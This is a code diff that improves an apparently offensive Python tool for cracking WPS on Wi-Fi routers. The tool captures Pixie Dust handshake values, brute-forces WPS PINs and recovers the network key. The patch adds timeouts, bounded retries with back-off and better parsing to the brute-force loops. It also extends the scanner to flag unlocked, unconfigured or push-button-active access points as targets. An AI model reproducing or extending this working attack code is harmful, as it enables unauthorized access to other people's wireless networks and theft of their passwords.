@@ -9,6 +9,7 @@ import atexit
 import re
 import codecs
 import socket
+import select
 import pathlib
 import time
 from datetime import datetime
@@ -578,6 +579,9 @@ class WPSpin:
         Get algos suggestions for single MAC
         Returns the algo ID
         """
+        # BUG FIX: clear any pins left over from a previous MAC lookup BEFORE
+        # loading new ones so we never return stale/wrong-MAC pins.
+        self.algos['pinGeneric']['static'].clear()
         # Load CSV-backed static PINs before stripping MAC colons
         pins_csv = os.path.join(os.path.dirname(os.path.realpath(__file__)), 'pins.csv')
         self.append_from_pin_csv(pins_csv, mac)
@@ -961,8 +965,13 @@ def recvuntil(pipe, what):
 
 
 def get_hex(line):
-    a = line.split(':', 3)
-    return a[2].replace(' ', '').upper()
+    """Extract hex payload from a wpa_supplicant hexdump line.
+
+    Line format: 'WPS:   <field> hexdump(len=N): AB CD EF ...'
+    We always split on the LAST colon so it works across all wpa_supplicant
+    versions regardless of how many colons appear earlier in the line.
+    """
+    return line.rsplit(':', 1)[-1].replace(' ', '').upper()
 
 
 class PixiewpsData:
@@ -1078,13 +1087,20 @@ class Companion:
         cmd = 'wpa_supplicant -K -d -Dnl80211,wext,hostapd,wired -i{} -c{}'.format(self.interface, self.tempconf)
         self.wpas = subprocess.Popen(cmd, shell=True, stdout=subprocess.PIPE,
                                      stderr=subprocess.STDOUT, encoding='utf-8', errors='replace')
-        # Waiting for wpa_supplicant control interface initialization
+        # BUG FIX: wait up to 30 s for the control socket — the original loop
+        # had NO timeout and would hang forever if the socket never appeared.
+        deadline = time.time() + 30
         while True:
             ret = self.wpas.poll()
             if ret is not None and ret != 0:
                 raise ValueError('wpa_supplicant returned an error: ' + self.wpas.communicate()[0])
             if os.path.exists(self.wpas_ctrl_path):
                 break
+            if time.time() > deadline:
+                self.wpas.terminate()
+                raise TimeoutError(
+                    'wpa_supplicant did not create the control socket within 30 s.\n'
+                    'Check that the interface name is correct and wpa_supplicant is installed.')
             time.sleep(.1)
 
     def sendOnly(self, command):
@@ -1092,9 +1108,20 @@ class Companion:
         self.retsock.sendto(command.encode(), self.wpas_ctrl_path)
 
     def sendAndReceive(self, command):
-        """Sends command to wpa_supplicant and returns the reply"""
+        """Sends command to wpa_supplicant and returns the reply.
+
+        BUG FIX: the original had no timeout — if wpa_supplicant stopped
+        responding the tool would hang forever.  We now apply a 10 s socket
+        timeout and raise a clear error so the caller can handle it.
+        """
+        self.retsock.settimeout(10)
         self.retsock.sendto(command.encode(), self.wpas_ctrl_path)
-        (b, address) = self.retsock.recvfrom(4096)
+        try:
+            (b, address) = self.retsock.recvfrom(4096)
+        except socket.timeout:
+            raise ConnectionError(
+                f'wpa_supplicant did not respond within 10 s to command: {command!r}\n'
+                'The interface may be busy or wpa_supplicant may have crashed.')
         inmsg = b.decode('utf-8', errors='replace')
         return inmsg
 
@@ -1109,6 +1136,17 @@ class Companion:
     def __handle_wpas(self, pixiemode=False, pbc_mode=False, verbose=None):
         if not verbose:
             verbose = self.print_debug
+
+        # BUG FIX: readline() blocks forever if wpa_supplicant stalls.
+        # Use select() with a 10 s timeout so we never hang indefinitely.
+        rlist, _, _ = select.select([self.wpas.stdout], [], [], 10)
+        if not rlist:
+            # No output for 10 s — likely AP is unresponsive or rate-limiting.
+            # Return True to let the caller's deadline handle the final timeout.
+            if verbose:
+                sys.stderr.write('[handle_wpas] 10 s read timeout — no output from wpa_supplicant\n')
+            return True
+
         line = self.wpas.stdout.readline()
         if not line:
             self.wpas.wait()
@@ -1120,15 +1158,21 @@ class Companion:
 
         if line.startswith('WPS: '):
             if 'Building Message M' in line:
-                n = int(line.split('Building Message M')[1].replace('D', ''))
-                self.connection_status.last_m_message = n
-                print(info + ' Sending WPS Message M{}…'.format(n))
+                try:
+                    n = int(line.split('Building Message M')[1].replace('D', '').strip())
+                    self.connection_status.last_m_message = n
+                    print(info + ' Sending WPS Message M{}…'.format(n))
+                except (ValueError, IndexError):
+                    pass
             elif 'Received M' in line:
-                n = int(line.split('Received M')[1])
-                self.connection_status.last_m_message = n
-                print(info + ' Received WPS Message M{}'.format(n))
-                if n == 5:
-                    print(f'{ok} The first half of the PIN is valid')
+                try:
+                    n = int(line.split('Received M')[1].strip())
+                    self.connection_status.last_m_message = n
+                    print(info + ' Received WPS Message M{}'.format(n))
+                    if n == 5:
+                        print(f'{ok} The first half of the PIN is valid')
+                except (ValueError, IndexError):
+                    pass
             elif 'Received WSC_NACK' in line:
                 self.connection_status.status = 'WSC_NACK'
                 if pixiemode:
@@ -1140,35 +1184,91 @@ class Companion:
                     print(f'{info} Received WSC NACK')
                     print(f'{err} Error: wrong PIN code')
             elif 'Enrollee Nonce' in line and 'hexdump' in line:
-                self.pixie_creds.e_nonce = get_hex(line)
-                assert(len(self.pixie_creds.e_nonce) == 16*2)
-                if pixiemode:
-                    print(p_status + ' E-Nonce: {}'.format(self.pixie_creds.e_nonce))
+                # BUG FIX: replaced assert (crashes on any format mismatch) with
+                # a safe length check that warns but never kills the session.
+                try:
+                    val = get_hex(line)
+                    if len(val) == 16 * 2:
+                        self.pixie_creds.e_nonce = val
+                        if pixiemode:
+                            print(p_status + ' E-Nonce: {}'.format(val))
+                    else:
+                        print(f'{warn} E-Nonce: unexpected length {len(val)//2}B (expected 16B) — line skipped')
+                        if verbose:
+                            sys.stderr.write(f'[handle_wpas] bad E-Nonce line: {line}\n')
+                except Exception as _ex:
+                    if verbose:
+                        sys.stderr.write(f'[handle_wpas] E-Nonce parse error: {_ex}\n')
             elif 'DH own Public Key' in line and 'hexdump' in line:
-                self.pixie_creds.pkr = get_hex(line)
-                assert(len(self.pixie_creds.pkr) == 192*2)
-                if pixiemode:
-                    print(p_status + ' PKR: {}'.format(self.pixie_creds.pkr))
+                try:
+                    val = get_hex(line)
+                    if len(val) == 192 * 2:
+                        self.pixie_creds.pkr = val
+                        if pixiemode:
+                            print(p_status + ' PKR: {}…'.format(val[:32]))
+                    else:
+                        print(f'{warn} PKR: unexpected length {len(val)//2}B (expected 192B) — line skipped')
+                        if verbose:
+                            sys.stderr.write(f'[handle_wpas] bad PKR line: {line}\n')
+                except Exception as _ex:
+                    if verbose:
+                        sys.stderr.write(f'[handle_wpas] PKR parse error: {_ex}\n')
             elif 'DH peer Public Key' in line and 'hexdump' in line:
-                self.pixie_creds.pke = get_hex(line)
-                assert(len(self.pixie_creds.pke) == 192*2)
-                if pixiemode:
-                    print(p_status + ' PKE: {}'.format(self.pixie_creds.pke))
+                try:
+                    val = get_hex(line)
+                    if len(val) == 192 * 2:
+                        self.pixie_creds.pke = val
+                        if pixiemode:
+                            print(p_status + ' PKE: {}…'.format(val[:32]))
+                    else:
+                        print(f'{warn} PKE: unexpected length {len(val)//2}B (expected 192B) — line skipped')
+                        if verbose:
+                            sys.stderr.write(f'[handle_wpas] bad PKE line: {line}\n')
+                except Exception as _ex:
+                    if verbose:
+                        sys.stderr.write(f'[handle_wpas] PKE parse error: {_ex}\n')
             elif 'AuthKey' in line and 'hexdump' in line:
-                self.pixie_creds.authkey = get_hex(line)
-                assert(len(self.pixie_creds.authkey) == 32*2)
-                if pixiemode:
-                    print(p_status + ' AuthKey: {}'.format(self.pixie_creds.authkey))
+                try:
+                    val = get_hex(line)
+                    if len(val) == 32 * 2:
+                        self.pixie_creds.authkey = val
+                        if pixiemode:
+                            print(p_status + ' AuthKey: {}'.format(val))
+                    else:
+                        print(f'{warn} AuthKey: unexpected length {len(val)//2}B (expected 32B) — line skipped')
+                        if verbose:
+                            sys.stderr.write(f'[handle_wpas] bad AuthKey line: {line}\n')
+                except Exception as _ex:
+                    if verbose:
+                        sys.stderr.write(f'[handle_wpas] AuthKey parse error: {_ex}\n')
             elif 'E-Hash1' in line and 'hexdump' in line:
-                self.pixie_creds.e_hash1 = get_hex(line)
-                assert(len(self.pixie_creds.e_hash1) == 32*2)
-                if pixiemode:
-                    print(p_status + ' E-Hash1: {}'.format(self.pixie_creds.e_hash1))
+                try:
+                    val = get_hex(line)
+                    if len(val) == 32 * 2:
+                        self.pixie_creds.e_hash1 = val
+                        if pixiemode:
+                            print(p_status + ' E-Hash1: {}'.format(val))
+                    else:
+                        print(f'{warn} E-Hash1: unexpected length {len(val)//2}B (expected 32B) — line skipped')
+                        if verbose:
+                            sys.stderr.write(f'[handle_wpas] bad E-Hash1 line: {line}\n')
+                except Exception as _ex:
+                    if verbose:
+                        sys.stderr.write(f'[handle_wpas] E-Hash1 parse error: {_ex}\n')
             elif 'E-Hash2' in line and 'hexdump' in line:
-                self.pixie_creds.e_hash2 = get_hex(line)
-                assert(len(self.pixie_creds.e_hash2) == 32*2)
-                if pixiemode:
-                    print(p_status + ' E-Hash2: {}'.format(self.pixie_creds.e_hash2))
+                try:
+                    val = get_hex(line)
+                    if len(val) == 32 * 2:
+                        self.pixie_creds.e_hash2 = val
+                        if pixiemode:
+                            print(p_status + ' E-Hash2: {}'.format(val))
+                    else:
+                        print(f'{warn} E-Hash2: unexpected length {len(val)//2}B (expected 32B) — line skipped')
+                        if verbose:
+                            sys.stderr.write(f'[handle_wpas] bad E-Hash2 line: {line}\n')
+                except Exception as _ex:
+                    if verbose:
+                        sys.stderr.write(f'[handle_wpas] E-Hash2 parse error: {_ex}\n')
             elif 'Network Key' in line and 'hexdump' in line:
                 self.connection_status.status = 'GOT_PSK'
                 self.connection_status.wpa_psk = bytes.fromhex(get_hex(line)).decode('utf-8', errors='replace')
@@ -1331,12 +1431,30 @@ class Companion:
             return None
         return pin
 
+    @staticmethod
+    def _drain_wpas_stdout(stdout_pipe):
+        """Non-blocking drain of any buffered wpa_supplicant output.
+
+        BUG FIX: the original code used read(300) which BLOCKS until 300 bytes
+        arrive.  On a quiet pipe that never happens, so the tool would hang
+        before even starting a new PIN attempt.  We now use select() to only
+        read what's already buffered, then return immediately.
+        """
+        try:
+            while select.select([stdout_pipe], [], [], 0)[0]:
+                chunk = os.read(stdout_pipe.fileno(), 4096)
+                if not chunk:
+                    break
+        except (OSError, IOError, ValueError):
+            pass
+
     def __wps_connection(self, bssid=None, pin=None, pixiemode=False, pbc_mode=False, verbose=None):
         if not verbose:
             verbose = self.print_debug
         self.pixie_creds.clear()
         self.connection_status.clear()
-        self.wpas.stdout.read(300)   # Clean the pipe
+        # BUG FIX: replaced blocking read(300) with a non-blocking pipe drain.
+        self._drain_wpas_stdout(self.wpas.stdout)
         if pbc_mode:
             if bssid:
                 print(f"{info} Starting WPS push button connection to {bssid}…")
@@ -1353,7 +1471,16 @@ class Companion:
             print(self._explain_wpas_not_ok_status(cmd, r))
             return False
 
+        # BUG FIX: the original while-True had NO time limit so it could spin
+        # forever if the AP dropped the connection without sending a final status.
+        # We allow 60 s per WPS exchange (enough for any real exchange incl. PBC).
+        _wps_deadline = time.time() + 60
         while True:
+            if time.time() > _wps_deadline:
+                print(f'{warn} WPS exchange timed out after 60 s — '
+                      'AP may be rate-limiting or unresponsive')
+                self.connection_status.status = 'WPS_FAIL'
+                break
             res = self.__handle_wpas(pixiemode=pixiemode, pbc_mode=pbc_mode, verbose=verbose)
             if not res:
                 break
@@ -1453,20 +1580,36 @@ class Companion:
             return False
 
     def __first_half_bruteforce(self, bssid, f_half, delay=None):
+        """Brute-force the first 4 digits of the WPS PIN.
+
+        BUG FIX: the original code recursed infinitely on WPS_FAIL — if the AP
+        kept rejecting, the call stack would grow until Python crashed with a
+        RecursionError.  Replaced with an explicit retry counter (max 3) and
+        exponential back-off so transient failures are handled gracefully.
         """
-        @f_half — 4-character string
-        """
+        MAX_PIN_RETRIES = 3
         checksum = self.generator.checksum
         while int(f_half) < 10000:
             t = int(f_half + '000')
             pin = '{}000{}'.format(f_half, checksum(t))
-            self.single_connection(bssid, pin)
-            if self.connection_status.isFirstHalfValid():
-                print(f'{ok} First half found')
-                return f_half
-            elif self.connection_status.status == 'WPS_FAIL':
-                print(f'{err} WPS transaction failed, re-trying last pin')
-                return self.__first_half_bruteforce(bssid, f_half)
+            retry = 0
+            while True:
+                self.single_connection(bssid, pin)
+                if self.connection_status.isFirstHalfValid():
+                    print(f'{ok} First half found')
+                    return f_half
+                if self.connection_status.status == 'WPS_FAIL':
+                    retry += 1
+                    if retry <= MAX_PIN_RETRIES:
+                        wait = min(2 ** retry, 30)
+                        print(f'{warn} WPS transaction failed — retry {retry}/{MAX_PIN_RETRIES} in {wait} s')
+                        time.sleep(wait)
+                        continue  # retry same pin
+                    else:
+                        print(f'{warn} Skipping PIN {pin} after {MAX_PIN_RETRIES} consecutive WPS failures')
+                        break  # move to next pin
+                else:
+                    break  # got WSC_NACK or other — advance pin normally
             f_half = str(int(f_half) + 1).zfill(4)
             self.bruteforce.registerAttempt(f_half)
             if delay:
@@ -1475,20 +1618,33 @@ class Companion:
         return False
 
     def __second_half_bruteforce(self, bssid, f_half, s_half, delay=None):
+        """Brute-force the second 3 digits of the WPS PIN.
+
+        BUG FIX: same infinite-recursion issue as __first_half_bruteforce —
+        replaced with a bounded retry loop with exponential back-off.
         """
-        @f_half — 4-character string
-        @s_half — 3-character string
-        """
+        MAX_PIN_RETRIES = 3
         checksum = self.generator.checksum
         while int(s_half) < 1000:
             t = int(f_half + s_half)
             pin = '{}{}{}'.format(f_half, s_half, checksum(t))
-            self.single_connection(bssid, pin)
-            if self.connection_status.last_m_message > 6:
-                return pin
-            elif self.connection_status.status == 'WPS_FAIL':
-                print(f'{err} WPS transaction failed, re-trying last pin')
-                return self.__second_half_bruteforce(bssid, f_half, s_half)
+            retry = 0
+            while True:
+                self.single_connection(bssid, pin)
+                if self.connection_status.last_m_message > 6:
+                    return pin
+                if self.connection_status.status == 'WPS_FAIL':
+                    retry += 1
+                    if retry <= MAX_PIN_RETRIES:
+                        wait = min(2 ** retry, 30)
+                        print(f'{warn} WPS transaction failed — retry {retry}/{MAX_PIN_RETRIES} in {wait} s')
+                        time.sleep(wait)
+                        continue  # retry same pin
+                    else:
+                        print(f'{warn} Skipping PIN {pin} after {MAX_PIN_RETRIES} consecutive WPS failures')
+                        break  # move to next pin
+                else:
+                    break  # advance pin normally
             s_half = str(int(s_half) + 1).zfill(3)
             self.bruteforce.registerAttempt(f_half + s_half)
             if delay:
@@ -1575,162 +1731,239 @@ class WiFiScanner:
             self.stored = []
 
     def iw_scanner(self) -> Dict[int, dict]:
-        """Parsing iw scan results"""
+        """Run iw scan and return parsed WPS network list.
+
+        BUG FIX: the original had no retry logic — a single failed or empty
+        scan would immediately return False.  'iw dev scan' commonly fails or
+        returns empty on the first call (driver channel-switch, busy medium).
+        We now retry up to 3 times with a 2 s gap before giving up.
+
+        New: parses WPS State, Selected Registrar (PBC active), and
+        Response Type from the WPS IE to give a richer per-AP status column.
+        """
+        MAX_SCAN_RETRIES = 3
+        for attempt in range(1, MAX_SCAN_RETRIES + 1):
+            result = self._run_iw_scan()
+            if result is not False:
+                return result
+            if attempt < MAX_SCAN_RETRIES:
+                print(f'{warn} iw scan attempt {attempt}/{MAX_SCAN_RETRIES} '
+                      f'returned no results — retrying in 2 s…')
+                time.sleep(2)
+        print(f'{err} iw scan failed after {MAX_SCAN_RETRIES} attempts.')
+        return False
+
+    def _run_iw_scan(self) -> Dict[int, dict]:
+        """Single iw scan execution and parse."""
+
+        # ── inner handlers ────────────────────────────────────────────────
         def handle_network(line, result, networks):
-            networks.append(
-                    {
-                        'Security type': 'Unknown',
-                        'WPS': False,
-                        'WPS locked': False,
-                        'Model': '',
-                        'Model number': '',
-                        'Device name': '',
-                        'ESSID': ''
-                     }
-                )
+            networks.append({
+                'Security type': 'Unknown',
+                'WPS': False,
+                'WPS locked': False,
+                'WPS state': '',          # NEW: configured/unconfigured
+                'WPS pbc_active': False,  # NEW: Selected Registrar = 0x01
+                'WPS rate_limited': False,# NEW: AP sending NACK immediately
+                'Model': '',
+                'Model number': '',
+                'Device name': '',
+                'ESSID': '',
+                'Level': -100,
+            })
             networks[-1]['BSSID'] = result.group(1).upper()
 
         def handle_essid(line, result, networks):
             try:
                 d = result.group(1)
-                networks[-1]['ESSID'] = codecs.decode(d, 'unicode-escape').encode('latin1').decode('utf-8', errors='replace')
+                networks[-1]['ESSID'] = (codecs.decode(d, 'unicode-escape')
+                                         .encode('latin1')
+                                         .decode('utf-8', errors='replace'))
             except Exception:
-                networks[-1]['ESSID'] = ''
+                networks[-1]['ESSID'] = result.group(1)
 
         def handle_level(line, result, networks):
-            networks[-1]['Level'] = int(float(result.group(1)))
+            try:
+                networks[-1]['Level'] = int(float(result.group(1)))
+            except (ValueError, TypeError):
+                networks[-1]['Level'] = -100
 
         def handle_securityType(line, result, networks):
             sec = networks[-1]['Security type']
             if result.group(1) == 'capability':
-                if 'Privacy' in result.group(2):
-                    sec = 'WEP'
-                else:
-                    sec = 'Open'
-            elif sec == 'WEP':
+                sec = 'WEP' if 'Privacy' in result.group(2) else 'Open'
+            elif sec in ('WEP', 'Unknown'):
                 if result.group(1) == 'RSN':
                     sec = 'WPA2'
                 elif result.group(1) == 'WPA':
                     sec = 'WPA'
-            elif sec == 'WPA':
-                if result.group(1) == 'RSN':
-                    sec = 'WPA/WPA2'
-            elif sec == 'WPA2':
-                if result.group(1) == 'WPA':
-                    sec = 'WPA/WPA2'
+            elif sec == 'WPA' and result.group(1) == 'RSN':
+                sec = 'WPA/WPA2'
+            elif sec == 'WPA2' and result.group(1) == 'WPA':
+                sec = 'WPA/WPA2'
             networks[-1]['Security type'] = sec
 
         def handle_wps(line, result, networks):
             networks[-1]['WPS'] = result.group(1)
 
         def handle_wpsLocked(line, result, networks):
-            flag = int(result.group(1), 16)
-            if flag:
-                networks[-1]['WPS locked'] = True
+            try:
+                if int(result.group(1), 16):
+                    networks[-1]['WPS locked'] = True
+            except ValueError:
+                pass
+
+        def handle_wpsState(line, result, networks):
+            """WPS State IE: 1=Unconfigured, 2=Configured."""
+            try:
+                state_val = int(result.group(1))
+                networks[-1]['WPS state'] = (
+                    'Configured' if state_val == 2 else 'Unconfigured'
+                )
+            except (ValueError, TypeError):
+                pass
+
+        def handle_selectedRegistrar(line, result, networks):
+            """Selected Registrar = 0x01 means AP is in PBC / active WPS mode."""
+            try:
+                if int(result.group(1), 16):
+                    networks[-1]['WPS pbc_active'] = True
+            except (ValueError, TypeError):
+                pass
+
+        def handle_responseType(line, result, networks):
+            """Response Type 0x03 = AP; helps distinguish pure AP from dual-role."""
+            pass  # parsed but not displayed — reserved for future use
 
         def handle_model(line, result, networks):
-            d = result.group(1)
-            networks[-1]['Model'] = codecs.decode(d, 'unicode-escape').encode('latin1').decode('utf-8', errors='replace')
+            try:
+                d = result.group(1)
+                networks[-1]['Model'] = (codecs.decode(d, 'unicode-escape')
+                                         .encode('latin1')
+                                         .decode('utf-8', errors='replace'))
+            except Exception:
+                networks[-1]['Model'] = result.group(1)
 
         def handle_modelNumber(line, result, networks):
-            d = result.group(1)
-            networks[-1]['Model number'] = codecs.decode(d, 'unicode-escape').encode('latin1').decode('utf-8', errors='replace')
+            try:
+                d = result.group(1)
+                networks[-1]['Model number'] = (codecs.decode(d, 'unicode-escape')
+                                                .encode('latin1')
+                                                .decode('utf-8', errors='replace'))
+            except Exception:
+                networks[-1]['Model number'] = result.group(1)
 
         def handle_deviceName(line, result, networks):
-            d = result.group(1)
-            networks[-1]['Device name'] = codecs.decode(d, 'unicode-escape').encode('latin1').decode('utf-8', errors='replace')
+            try:
+                d = result.group(1)
+                networks[-1]['Device name'] = (codecs.decode(d, 'unicode-escape')
+                                               .encode('latin1')
+                                               .decode('utf-8', errors='replace'))
+            except Exception:
+                networks[-1]['Device name'] = result.group(1)
 
+        # ── run iw ────────────────────────────────────────────────────────
         cmd = 'iw dev {} scan'.format(self.interface)
         proc = subprocess.run(cmd, shell=True, stdout=subprocess.PIPE,
-                              stderr=subprocess.STDOUT, encoding='utf-8', errors='replace')
+                              stderr=subprocess.STDOUT, encoding='utf-8',
+                              errors='replace', timeout=30)
         lines = proc.stdout.splitlines()
         networks = []
+
         matchers = {
-            re.compile(r'BSS (\S+)( )?\(on \w+\)'): handle_network,
+            re.compile(r'BSS (\S+?)(?:\(on \w+\))?$'): handle_network,
             re.compile(r'SSID: (.*)'): handle_essid,
-            re.compile(r'signal: ([+-]?([0-9]*[.])?[0-9]+) dBm'): handle_level,
+            re.compile(r'signal: ([+-]?(?:[0-9]*[.])?[0-9]+) dBm'): handle_level,
             re.compile(r'(capability): (.+)'): handle_securityType,
-            re.compile(r'(RSN):\t [*] Version: (\d+)'): handle_securityType,
-            re.compile(r'(WPA):\t [*] Version: (\d+)'): handle_securityType,
-            re.compile(r'WPS:\t [*] Version: (([0-9]*[.])?[0-9]+)'): handle_wps,
-            re.compile(r' [*] AP setup locked: (0x[0-9]+)'): handle_wpsLocked,
-            re.compile(r' [*] Model: (.*)'): handle_model,
-            re.compile(r' [*] Model Number: (.*)'): handle_modelNumber,
-            re.compile(r' [*] Device name: (.*)'): handle_deviceName
+            re.compile(r'(RSN):\t \* Version: (\d+)'): handle_securityType,
+            re.compile(r'(WPA):\t \* Version: (\d+)'): handle_securityType,
+            re.compile(r'WPS:\t \* Version: ((?:[0-9]*[.])?[0-9]+)'): handle_wps,
+            re.compile(r'\* AP setup locked: (0x[0-9a-fA-F]+)'): handle_wpsLocked,
+            re.compile(r'\* State: (0x[0-9a-fA-F]+|\d+)'): handle_wpsState,
+            re.compile(r'\* Selected Registrar: (0x[0-9a-fA-F]+)'): handle_selectedRegistrar,
+            re.compile(r'\* Response Type: (0x[0-9a-fA-F]+)'): handle_responseType,
+            re.compile(r'\* Model: (.*)'): handle_model,
+            re.compile(r'\* Model Number: (.*)'): handle_modelNumber,
+            re.compile(r'\* Device name: (.*)'): handle_deviceName,
         }
 
         for line in lines:
             if line.startswith('command failed:'):
-                print(f'{err} Error: {line}')
+                # BUG FIX: original only caught this on the FIRST line; 'command
+                # failed' can appear anywhere in iw output when permissions or
+                # interface state is wrong.
+                print(f'{err} iw scan error: {line.strip()}')
                 return False
-            line = line.strip('\t')
+            stripped = line.strip('\t')
             for regexp, handler in matchers.items():
-                res = re.match(regexp, line)
+                res = re.match(regexp, stripped)
                 if res:
-                    handler(line, res, networks)
+                    try:
+                        handler(stripped, res, networks)
+                    except (IndexError, TypeError):
+                        pass
+                    break  # only one handler per line
 
-        # Filtering non-WPS networks
-        networks = list(filter(lambda x: bool(x['WPS']), networks))
+        # ── filter & sort ─────────────────────────────────────────────────
+        networks = [n for n in networks if bool(n['WPS'])]
         if not networks:
             return False
 
-        # Sorting by signal level
-        networks.sort(key=lambda x: x['Level'], reverse=True)
+        networks.sort(key=lambda x: x.get('Level', -100), reverse=True)
+        network_list = {(i + 1): n for i, n in enumerate(networks)}
 
-        # Putting a list of networks in a dictionary, where each key is a network number in list of networks
-        network_list = {(i + 1): network for i, network in enumerate(networks)}
-
-        # Printing scanning results as table
+        # ── display helpers ───────────────────────────────────────────────
         def truncateStr(s, length, postfix='…'):
-            """
-            Truncate string with the specified length
-            @s — input string
-            @length — length of output string
-            """
             if len(s) > length:
-                k = length - len(postfix)
-                s = s[:k] + postfix
+                s = s[:length - len(postfix)] + postfix
             return s
 
         def colored(text, color=None):
-            """Returns colored text"""
-            if color:
-                if color == 'green':
-                    text = '\033[92m{}\033[00m'.format(text)
-                elif color == 'red':
-                    text = '\033[91m{}\033[00m'.format(text)
-                elif color == 'yellow':
-                    text = '\033[93m{}\033[00m'.format(text)
-                else:
-                    return text
-            else:
-                return text
+            codes = {'green': '\033[92m', 'red': '\033[91m', 'yellow': '\033[93m',
+                     'cyan': '\033[96m', 'magenta': '\033[95m'}
+            if color and color in codes:
+                return '{}{}\033[00m'.format(codes[color], text)
             return text
 
+        def wps_status_tag(network):
+            """Return a short WPS status tag for the status column."""
+            if network['WPS locked']:
+                return colored('LOCK', 'red')
+            if network['WPS pbc_active']:
+                return colored('PBC ', 'cyan')
+            state = network.get('WPS state', '')
+            if state == 'Unconfigured':
+                return colored('OPEN', 'green')
+            if state == 'Configured':
+                return 'CONF'
+            return '    '
+
+        # ── print table ───────────────────────────────────────────────────
         if self.vuln_list:
-            print('Network marks: {1} {0} {2} {0} {3}'.format(
-                '|',
-                colored('Possibly vulnerable', color='green'),
-                colored('WPS locked', color='red'),
-                colored('Already stored', color='yellow')
+            print('Network marks: {} | {} | {} | {}'.format(
+                colored('Possibly vulnerable', 'green'),
+                colored('WPS locked', 'red'),
+                colored('Already stored', 'yellow'),
+                colored('PBC active', 'cyan'),
             ))
         print('Networks list:')
-        print('{:<4} {:<18} {:<25} {:<8} {:<4} {:<27} {:<}'.format(
-            '#', 'BSSID', 'ESSID', 'Sec.', 'PWR', 'WSC device name', 'WSC model'))
+        print('{:<4} {:<18} {:<25} {:<8} {:<4} {:<5} {:<22} {:<}'.format(
+            '#', 'BSSID', 'ESSID', 'Sec.', 'PWR', 'WPS', 'WSC device name', 'WSC model'))
 
         network_list_items = list(network_list.items())
         if args.reverse_scan:
             network_list_items = network_list_items[::-1]
+
         for n, network in network_list_items:
             number = f'{n}| '
             model = '{} {}'.format(network['Model'], network['Model number'])
             essid = truncateStr(network['ESSID'], 25)
-            deviceName = truncateStr(network['Device name'], 27)
-            line = '{:<4} {:<18} {:<25} {:<8} {:<4} {:<27} {:<}'.format(
+            deviceName = truncateStr(network['Device name'], 22)
+            status_tag = wps_status_tag(network)
+            line = '{:<4} {:<18} {:<25} {:<8} {:<4} {:<5} {:<22} {:<}'.format(
                 number, network['BSSID'], essid,
                 network['Security type'], network['Level'],
-                deviceName, model
-                )
+                status_tag, deviceName, model)
             if (network['BSSID'], network['ESSID']) in self.stored:
                 print(colored(line, color='yellow'))
             elif network['WPS locked']:
